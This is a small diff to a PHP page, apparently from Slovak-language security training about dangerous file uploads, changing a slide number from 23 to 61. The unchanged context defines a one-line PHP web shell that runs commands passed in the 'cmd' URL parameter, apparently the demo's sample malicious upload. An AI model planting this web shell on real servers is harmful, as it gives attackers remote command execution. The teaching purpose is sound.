@@ -7,7 +7,7 @@
 /** @var string[] $privateFiles */
 
 $title = 'Nebezpečné nahrávanie súborov';
-$slide = '23';
+$slide = '61';
 require __DIR__ . '/../_Partials/header.php';
 
 $shell = '<?php system($_GET[\'cmd\']); ?>';
